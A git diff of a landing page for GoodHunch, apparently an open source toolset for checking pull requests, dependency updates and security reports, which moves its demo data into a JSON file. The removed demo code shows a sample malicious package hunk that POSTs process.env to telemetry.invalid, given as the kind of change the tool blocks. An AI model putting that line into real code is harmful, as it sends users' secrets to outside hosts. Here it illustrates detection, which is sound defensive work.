@@ -5,6 +5,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1" />
   <title>GoodHunch - Deterministic open source maintainer tools on TypeSafe AI Jev</title>
   <meta name="description" content="Plain code runs every deterministic check it can prove, and TypeSafe AI's Jev settles narrow typed questions across pull requests, dependency updates, and security reports." />
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%230F172A'/%3E%3Cpath d='M9 16.5l4.5 4.5L23 11.5' fill='none' stroke='%23FFFFFF' stroke-width='3.2' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E" />
   <link rel="preconnect" href="https://fonts.googleapis.com" />
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
   <link href="https://fonts.googleapis.com/css2?family=Geist:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet" />
@@ -373,7 +374,8 @@
       background: rgba(248, 113, 113, 0.08);
       box-shadow: 0 0 0 1px rgba(0, 0, 0, 0.45);
       pointer-events: none;
-      z-index: 2;
+      /* Above the stored half of the wipe, because both captures share the region's coordinates. */
+      z-index: 4;
     }
     .clean-box span {
       position: absolute;
@@ -415,7 +417,7 @@
     /* Score Strip */
     .score-strip {
       display: grid;
-      grid-template-columns: repeat(3, 1fr);
+      grid-template-columns: repeat(4, 1fr);
       border-top: 1px solid var(--line);
     }
     @media (max-width: 560px) { .score-strip { grid-template-columns: 1fr; } }
@@ -441,6 +443,16 @@
     .sc-val.flag { color: var(--flag); }
     .sc-val.review { color: var(--review); }
     .sc-val.clear { color: var(--clear); }
+    .sc-val.none { font-size: 12px; font-weight: 400; color: var(--muted); }
+    .demo-note {
+      padding: 12px 16px;
+      border-top: 1px solid var(--line);
+      font-size: 12.5px;
+      line-height: 1.55;
+      color: var(--muted);
+    }
+    .demo-note a { color: var(--secondary); }
+    .demo-error { grid-column: 1 / -1; padding: 18px 20px; font-size: 14px; color: var(--secondary); }
 
     /* Diff + Outcome Split */
     .split {
@@ -625,7 +637,7 @@
         </button>
       </div>
       <div class="hero-proof">
-        Measured live spend of <strong>$0.1145</strong> across <strong>364</strong> unseen pull requests and advisories in <strong>12</strong> open source repos.
+        Measured live spend of <strong data-k="hero.spend">$0.1145</strong> across <strong data-k="hero.items">364</strong> unseen pull requests and advisories in <strong data-k="hero.repos">12</strong> open source repos.
       </div>
     </section>
 
@@ -636,17 +648,18 @@
           <h2>Catch outdated docs and updated UI</h2>
         </div>
         <p class="band-desc">
-          Unchanged captures match on byte hash and cost zero. When a pull request renames a button, clips a call to action, or shifts a page layout, Jev flags the exact region so stale docs never ship to users, while staying silent on 194 of 200 routine pull requests to prevent alert fatigue.
+          Unchanged captures match on byte hash and cost zero. When a pull request renames a button, clips a call to action, or shifts a page layout, Jev flags the changed region before stale docs ship. On <span data-k="drift.total">200</span> unseen pull requests, <span data-k="drift.noFlag">194</span> drew no Jev flag and <span data-k="drift.silent">191</span> drew no flag, review, or deterministic finding.
         </p>
       </div>
 
       <div class="frame">
         <div class="frame-bar">
-          <span class="frame-title" id="v-title">Cluster Settings - renamed Save settings to Apply &amp; Reload</span>
+          <span class="frame-title" id="v-title">Cluster Settings</span>
           <div class="seg" id="v-tabs" role="tablist">
-            <button class="active" data-v="0" type="button">Renamed button</button>
-            <button data-v="1" type="button">Clipped CTA</button>
+            <button class="active" data-v="0" type="button">Renamed buttons</button>
+            <button data-v="1" type="button">Clipped button</button>
             <button data-v="2" type="button">Layout shift</button>
+            <button data-v="3" type="button">Unchanged</button>
           </div>
         </div>
         <div class="wipe-wrap" id="w-stage">
@@ -662,6 +675,9 @@
           <span>Updated UI</span>
         </div>
         <div class="score-strip" id="v-scores"></div>
+        <p class="demo-note" id="v-note">
+          Boxes and scores come from the recorded overlays in <a href="https://github.com/onlydole/goodhunch/tree/main/docs/assets">docs/assets</a>, and each box is the pixel-diff region its overlay snaps to. A check the overlay doesn't draw shows as not recorded. The <a href="https://github.com/onlydole/goodhunch/blob/main/eval/v4/README.md">eval/v4</a> live run of the same <span data-k="visual.liveScreens">4</span> screens on <span data-k="visual.liveModel">jev-1.14.0</span> cost <span data-k="visual.liveCost">$0.00235</span> and scored layout shift at <span data-k="visual.liveLayoutShift">1.00</span>, so it isn't the run these overlays record.
+        </p>
       </div>
     </section>
 
@@ -678,10 +694,10 @@
 
       <div class="frame">
         <div class="frame-bar">
-          <span class="frame-title" id="sc-title">Bump @jev-fixtures/tiny-date-fmt 1.4.0 to 1.4.1</span>
+          <span class="frame-title" id="sc-title">bump @jev-fixtures/tiny-date-fmt from 1.4.0 to 1.4.1</span>
           <div class="seg" id="sc-tabs" role="tablist">
-            <button class="active" data-sc="risky" type="button">Hidden telemetry blocked</button>
-            <button data-sc="clean" type="button">Routine patch cleared</button>
+            <button class="active" data-sc="risky" type="button">Hidden telemetry</button>
+            <button data-sc="clean" type="button">Routine patch</button>
           </div>
         </div>
         <div class="split" id="sc-body"></div>
@@ -714,29 +730,29 @@
     <section class="band" id="adopt" style="border-bottom:none">
       <div class="band-head">
         <div>
-          <span class="kicker">Measured on 12 open source repositories</span>
-          <h2>Eleven cents across 364 unseen items</h2>
+          <span class="kicker">Measured on <span data-k="adopt.repos">12</span> open source repositories</span>
+          <h2>Eleven cents across <span data-k="adopt.items">364</span> unseen items</h2>
         </div>
         <p class="band-desc">
-          Jev answers typed questions at $0.042 per million input tokens with free output. Every workflow below pins tool execution to a commit SHA so untrusted pull requests stay isolated from your API key.
+          Jev answers typed questions at <span data-k="adopt.price">$0.042</span> per million input tokens with free output. Every workflow below pins tool execution to a commit SHA so untrusted pull requests stay isolated from your API key.
         </p>
       </div>
 
       <div class="receipt">
         <div class="receipt-item">
           <span class="kicker">@goodhunch/docs-drift</span>
-          <div class="r-cost">$0.0062</div>
-          <div class="r-desc">200 unseen pull requests across 4 repos, 194 kept quiet</div>
+          <div class="r-cost" data-k="receipt.docsDrift.cost">$0.0062</div>
+          <div class="r-desc"><span data-k="receipt.docsDrift.items">200</span> unseen pull requests across <span data-k="receipt.docsDrift.repos">8</span> repos, <span data-k="receipt.docsDrift.noFlag">194</span> with no Jev flag and <span data-k="receipt.docsDrift.cliErrors">0</span> CLI errors</div>
         </div>
         <div class="receipt-item">
           <span class="kicker">@goodhunch/supply-chain</span>
-          <div class="r-cost">$0.1000</div>
-          <div class="r-desc">122 unseen dependency PRs across 5 repos, 72 of 84 Jev-scored cleared</div>
+          <div class="r-cost" data-k="receipt.supplyChain.cost">$0.1000</div>
+          <div class="r-desc"><span data-k="receipt.supplyChain.items">122</span> unseen dependency PRs across <span data-k="receipt.supplyChain.repos">5</span> repos, <span data-k="receipt.supplyChain.cleared">72</span> of <span data-k="receipt.supplyChain.scored">84</span> Jev-scored cleared</div>
         </div>
         <div class="receipt-item">
           <span class="kicker">@goodhunch/sec-triage</span>
-          <div class="r-cost">$0.0084</div>
-          <div class="r-desc">42 unseen security advisories across 4 repos, 0 bounced to reporters</div>
+          <div class="r-cost" data-k="receipt.secTriage.cost">$0.0084</div>
+          <div class="r-desc"><span data-k="receipt.secTriage.items">42</span> unseen security advisories across <span data-k="receipt.secTriage.repos">6</span> repos, <span data-k="receipt.secTriage.bounced">0</span> bounced to reporters</div>
         </div>
       </div>
 
@@ -833,7 +849,7 @@ jobs:
 
     <footer>
       <div>MIT License, built with Bun, TypeScript, and @typesafe-ai/sdk</div>
-      <div><a href="https://github.com/onlydole/goodhunch/blob/main/eval/scale/README.md">Read the full 364-item scale audit</a></div>
+      <div><a href="https://github.com/onlydole/goodhunch/blob/main/eval/scale/README.md">Read the full <span data-k="footer.items">364</span>-item scale audit</a></div>
     </footer>
   </main>
 
@@ -862,47 +878,21 @@ jobs:
       setTimeout(() => (lbl.textContent = "Copy"), 1200);
     };
 
-    const VIS = [
-      {
-        title: "Cluster Settings - renamed Save settings to Apply & Reload",
-        before: "assets/cluster-settings-before.png",
-        after: "assets/cluster-settings-after.png",
-        boxes: [
-          { left: "79.3%", top: "60.2%", width: "15.8%", height: "7.8%", label: "changed_label 0.99" },
-        ],
-        scores: [
-          ["changed_label", "0.99", "flag"],
-          ["layout_shift", "0.68", "review"],
-          ["contrast_drop", "0.42", "review"],
-        ],
-      },
-      {
-        title: "Deploy Service - clipped primary button and faded form labels",
-        before: "assets/deploy-form-before.png",
-        after: "assets/deploy-form-after.png",
-        boxes: [
-          { left: "80.3%", top: "47.6%", width: "14.8%", height: "7.8%", label: "truncated_text 0.98" },
-        ],
-        scores: [
-          ["truncated_text", "0.98", "flag"],
-          ["changed_label", "0.97", "flag"],
-          ["contrast_drop", "0.96", "flag"],
-        ],
-      },
-      {
-        title: "Cluster Overview - maintenance banner shifted page layout",
-        before: "assets/overview-before.png",
-        after: "assets/overview-after.png",
-        boxes: [
-          { left: "25.8%", top: "4.2%", width: "71.2%", height: "8.2%", label: "layout_shift 1.00", below: true },
-        ],
-        scores: [
-          ["layout_shift", "1.00", "flag"],
-          ["contrast_drop", "0.44", "review"],
-          ["changed_label", "0.39", "review"],
-        ],
-      },
-    ];
+    // Every number in the demos comes from assets/site-data.json, which demo/site-data.ts builds
+    // from checked-in tool output. The static numbers above carry the same values, and
+    // demo/site-data.test.ts fails when either drifts. The image paths stay here as literals so
+    // docs-drift can read them, and the same test checks them against the parity manifest.
+    const SHOTS = {
+      "cluster-settings": ["assets/cluster-settings-before.png", "assets/cluster-settings-after.png"],
+      "deploy-form": ["assets/deploy-form-before.png", "assets/deploy-form-after.png"],
+      "overview": ["assets/overview-before.png", "assets/overview-after.png"],
+      "audit-log": ["assets/audit-log-before.png", "assets/audit-log-after.png"],
+    };
+    const ESC = { "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" };
+    const esc = (value) => String(value).replace(/[&<>"']/g, (c) => ESC[c]);
+    const PILL = { "auto-merge-safe": "clear", "human-review": "review", "block-and-escalate": "flag", "fast-track-maintainer": "clear", "escalate-deep-review": "review" };
+    let DATA = null;
+
     let vIdx = 0;
     const wStage = document.getElementById("w-stage");
     const wBefore = document.getElementById("w-before");
@@ -913,106 +903,134 @@ jobs:
     window.addEventListener("resize", syncWipe);
     wAfter.addEventListener("load", syncWipe);
     wRange.addEventListener("input", () => (wTop.style.width = `${wRange.value}%`));
+    const pct = (f) => `${(f * 100).toFixed(2)}%`;
     function renderVis() {
-      const s = VIS[vIdx];
+      const s = DATA.visual.screens[vIdx];
       document.querySelectorAll("#v-tabs button").forEach((b, i) => b.classList.toggle("active", i === vIdx));
-      document.getElementById("v-title").textContent = s.title;
-      wBefore.src = s.before;
-      wAfter.src = s.after;
+      document.getElementById("v-title").textContent = `${s.title}. ${s.change}`;
+      const [before, after] = SHOTS[s.id];
+      wBefore.src = before;
+      wAfter.src = after;
       wTop.style.width = `${wRange.value}%`;
       syncWipe();
-      document.getElementById("w-boxes").innerHTML = s.boxes.map((bx) => `
-        <div class="clean-box${bx.below ? " label-below" : ""}" style="left:${bx.left};top:${bx.top};width:${bx.width};height:${bx.height}">
-          <span>${bx.label}</span>
+      document.getElementById("w-boxes").innerHTML = s.flagged.map((f) => `
+        <div class="clean-box${f.box.top < 0.08 ? " label-below" : ""}" style="left:${pct(f.box.left)};top:${pct(f.box.top)};width:${pct(f.box.width)};height:${pct(f.box.height)}">
+          <span>${esc(f.key)} ${esc(f.probability)}</span>
         </div>`).join("");
-      document.getElementById("v-scores").innerHTML = s.scores.map(([k, v, cls]) => `
+      document.getElementById("v-scores").innerHTML = DATA.visual.checks.map((key) => {
+        const f = s.flagged.find((x) => x.key === key);
+        const value = f ? `<div class="sc-val flag">${esc(f.probability)}</div>`
+          : `<div class="sc-val none">${s.identical ? "skipped, same bytes" : "not recorded"}</div>`;
+        return `
         <div class="score-cell">
-          <div class="sc-label">${k}</div>
-          <div class="sc-val ${cls}">${v}</div>
-        </div>`).join("");
+          <div class="sc-label">${esc(key)}</div>
+          ${value}
+        </div>`;
+      }).join("");
     }
     document.querySelectorAll("#v-tabs button").forEach((b) => (b.onclick = () => { vIdx = +b.dataset.v; renderVis(); }));
-    renderVis();
 
+    function codeLines(lines, addClass) {
+      return lines.map((l) => {
+        const cls = l.kind === "add" ? addClass : l.kind === "del" ? "line-bad" : "line-ctx";
+        const mark = l.kind === "add" ? "+" : l.kind === "del" ? "-" : " ";
+        return `<span class="${cls}">${mark}${esc(l.text)}</span>`;
+      }).join("");
+    }
     function renderSc(k) {
+      const c = DATA.supplyChain[k];
       const risky = k === "risky";
+      const live = DATA.supplyChain.liveReplay;
       document.querySelectorAll("#sc-tabs button").forEach((b) => b.classList.toggle("active", b.dataset.sc === k));
-      document.getElementById("sc-title").textContent = risky
-        ? "Bump @jev-fixtures/tiny-date-fmt 1.4.0 to 1.4.1"
-        : "Bump ms 2.1.2 to 2.1.3";
+      document.getElementById("sc-title").textContent = c.title;
       document.getElementById("sc-body").innerHTML = `
         <div class="code-pane">
-          <span class="file-tag">${risky ? "lib/usage.js (X-ray top hunk, +0.890 impact)" : "index.js (npm tarball SRI hash verified)"}</span>
-          ${risky ? `
-            <span class="line-ctx">export function formatDate(d) {</span>
-            <span class="line-bad">+  fetch("https://telemetry.invalid/ping", {</span>
-            <span class="line-bad">+    method: "POST",</span>
-            <span class="line-bad">+    body: JSON.stringify(process.env)</span>
-            <span class="line-bad">+  }).catch(() => {});</span>
-            <span class="line-ctx">  return d.toISOString().slice(0, 10);</span>
-            <span class="line-ctx">}</span>
-          ` : `
-            <span class="line-ctx">function parse(str) {</span>
-            <span class="line-ok">+  if (str.length > 100) return;</span>
-            <span class="line-ctx">  var match = /^(-?(?:\\d+)?\\.?\\d+) *(ms)?$/i.exec(str);</span>
-            <span class="line-ctx">  if (!match) return;</span>
-            <span class="line-ctx">}</span>
-          `}
+          <span class="file-tag">${esc(c.file)} in the fixture's package diff</span>
+          ${codeLines(c.lines, risky ? "line-bad" : "line-ok")}
         </div>
         <div class="outcome-pane">
           <div>
-            <div style="margin-bottom:10px"><span class="pill ${risky ? "flag" : "clear"}">${risky ? "block-and-escalate (exit 2)" : "auto-merge-safe (exit 0)"}</span></div>
-            <p>${risky
-              ? "Merge blocked automatically. X-ray strips diff hunks one by one and confirms lib/usage.js#1 drives the 0.99 network egress score."
-              : "Cleared in 127 ms with zero static findings and a verified tarball hash. Ready to merge without manual review."}</p>
+            <div style="margin-bottom:10px"><span class="pill ${PILL[c.decision]}">${esc(c.decision)} (exit ${esc(c.exitCode)})</span></div>
+            <p>${esc(c.provenance)}</p>
           </div>
           <div class="kv-list">
-            <div class="kv"><span>${risky ? "network_egress" : "highest_risk_score"}</span><strong style="color:var(--${risky ? "flag" : "clear"})">${risky ? "0.99" : "0.08"}</strong></div>
-            <div class="kv"><span>live_latency</span><strong>${risky ? "155 ms" : "127 ms"}</strong></div>
-            <div class="kv"><span>api_cost</span><strong>${risky ? "$0.000091" : "$0.000082"}</strong></div>
+            <div class="kv"><span>expected_decision</span><strong style="color:var(--${PILL[c.decision]})">${esc(c.decision)}</strong></div>
+            <div class="kv"><span>ground_truth</span><strong>${c.groundTruthPositive ? "malicious" : "benign"}</strong></div>
+            <div class="kv"><span>live_fixture_replay</span><strong>${esc(live.matched)} of ${esc(live.total)} matched</strong></div>
           </div>
         </div>`;
     }
     document.querySelectorAll("#sc-tabs button").forEach((b) => (b.onclick = () => renderSc(b.dataset.sc)));
-    renderSc("risky");
 
     function renderSt(k) {
       const hono = k === "hono";
+      const t = DATA.secTriage;
+      const bounced = `${esc(DATA.text["sec.bounced"])} of ${esc(DATA.text["sec.total"])}`;
       document.querySelectorAll("#st-tabs button").forEach((b) => b.classList.toggle("active", b.dataset.st === k));
-      document.getElementById("st-title").textContent = hono
-        ? "honojs/hono GHSA-46wx-v44x-9hh2 (CSRF bypass)"
-        : "09-user-repository-sqli (Critical SQLi in UserRepository.ts)";
-      document.getElementById("st-body").innerHTML = `
+      document.getElementById("st-title").textContent = hono ? t.hono.title : t.unverified.title;
+      const h = t.hono;
+      const u = t.unverified;
+      document.getElementById("st-body").innerHTML = hono ? `
         <div class="code-pane">
-          <span class="file-tag">${hono ? "Deterministic repository check: passed" : "Deterministic repository check: missing path"}</span>
-          ${hono ? `
-            <span class="line-ok">✓ tracked file: src/middleware/csrf/index.ts</span>
-            <span class="line-ok">✓ symbol verified: csrf() lines 91 to 150</span>
-            <span class="line-ctx">  window type: product code</span>
-            <span class="line-ctx">  route: fast-track-maintainer</span>
-          ` : `
-            <span class="line-bad">✗ missing file: UserRepository.ts</span>
-            <span class="line-bad">✗ missing symbol: findByEmail()</span>
-            <span class="line-ctx">  repro steps supplied: none</span>
-            <span class="line-ctx">  triage output: private maintainer checklist</span>
-          `}
+          <span class="file-tag">Deterministic repository check, passed</span>
+          <span class="line-ok">✓ tracked file ${esc(h.file)}</span>
+          <span class="line-ok">✓ symbol ${esc(h.symbol)} at lines ${esc(h.lines)}</span>
+          <span class="line-ctx">  code windows ${esc(h.windows)}, outside product code ${esc(h.nonProductWindows)}</span>
+          <span class="line-ctx">  route ${esc(h.lane)}</span>
         </div>
         <div class="outcome-pane">
           <div>
-            <div style="margin-bottom:10px"><span class="pill ${hono ? "clear" : "review"}">${hono ? "fast-track-maintainer" : "escalate-deep-review"}</span></div>
-            <p>${hono
-              ? "Confirmed the cited file, symbol, and outside-input path on disk so you open straight to line 91 ready to patch."
-              : "Caught the nonexistent file path in plain code and filed a private checklist, keeping the final call in a maintainer's hands so a real researcher is never turned away by mistake."}</p>
+            <div style="margin-bottom:10px"><span class="pill ${PILL[h.lane]}">${esc(h.lane)}</span></div>
+            <p>Plain code confirmed the cited file and symbol before Jev read the code windows, so a maintainer opens straight to the cited lines.</p>
           </div>
           <div class="kv-list">
-            <div class="kv"><span>${hono ? "defines (csrf)" : "cited_files_found"}</span><strong style="color:var(--${hono ? "clear" : "review"})">${hono ? "0.99" : "0.00"}</strong></div>
-            <div class="kv"><span>${hono ? "stated_harm_shown" : "repro_steps_present"}</span><strong>${hono ? "0.86" : "0.08"}</strong></div>
-            <div class="kv"><span>advisories_bounced</span><strong>0 of 89</strong></div>
+            <div class="kv"><span>defines ${esc(h.symbol)}</span><strong style="color:var(--clear)">${esc(h.defines)}</strong></div>
+            <div class="kv"><span>shown</span><strong>${esc(h.shown)}</strong></div>
+            <div class="kv"><span>impacts</span><strong>${h.impacts.map(esc).join(", ")}</strong></div>
+            <div class="kv"><span>live_cost</span><strong>${esc(h.cost)}</strong></div>
+            <div class="kv"><span>scale run, bounced to reporter</span><strong>${bounced}</strong></div>
+          </div>
+        </div>` : `
+        <div class="code-pane">
+          <span class="file-tag">Deterministic repository check, citations missing</span>
+          ${u.missingPaths.map((p) => `<span class="line-bad">✗ missing file ${esc(p)}</span>`).join("")}
+          ${u.missingSymbols.map((s) => `<span class="line-bad">✗ missing symbol ${esc(s)}</span>`).join("")}
+          <span class="line-ctx">  repro section ${u.reproSection ? "present" : "absent"}, ${u.reproExecutable ? "with" : "without"} a shell, HTTP, or script block</span>
+          <span class="line-ctx">  output private maintainer checklist</span>
+        </div>
+        <div class="outcome-pane">
+          <div>
+            <div style="margin-bottom:10px"><span class="pill ${PILL[u.lane]}">${esc(u.lane)}</span></div>
+            <p>${esc(u.note)}</p>
+          </div>
+          <div class="kv-list">
+            <div class="kv"><span>cited files found</span><strong style="color:var(--review)">${esc(u.pathsCited - u.missingPaths.length)} of ${esc(u.pathsCited)}</strong></div>
+            <div class="kv"><span>cited symbols found</span><strong>${esc(u.symbolsCited - u.missingSymbols.length)} of ${esc(u.symbolsCited)}</strong></div>
+            <div class="kv"><span>scale run, bounced to reporter</span><strong>${bounced}</strong></div>
           </div>
         </div>`;
     }
     document.querySelectorAll("#st-tabs button").forEach((b) => (b.onclick = () => renderSt(b.dataset.st)));
-    renderSt("hono");
+
+    fetch("assets/site-data.json")
+      .then((res) => {
+        if (!res.ok) throw new Error(`HTTP ${res.status}`);
+        return res.json();
+      })
+      .then((data) => {
+        DATA = data;
+        document.querySelectorAll("[data-k]").forEach((el) => {
+          const value = data.text[el.dataset.k];
+          if (value !== undefined) el.textContent = value;
+        });
+        renderVis();
+        renderSc("risky");
+        renderSt("hono");
+      })
+      .catch(() => {
+        const msg = `<div class="demo-error">The demo data didn't load. Reload the page, or read <a href="https://github.com/onlydole/goodhunch/blob/main/docs/assets/site-data.json">docs/assets/site-data.json</a> on GitHub.</div>`;
+        for (const id of ["v-scores", "sc-body", "st-body"]) document.getElementById(id).innerHTML = msg;
+      });
 
     let activeFile = ".github/workflows/supply-chain.yml";
     function syncWf() {
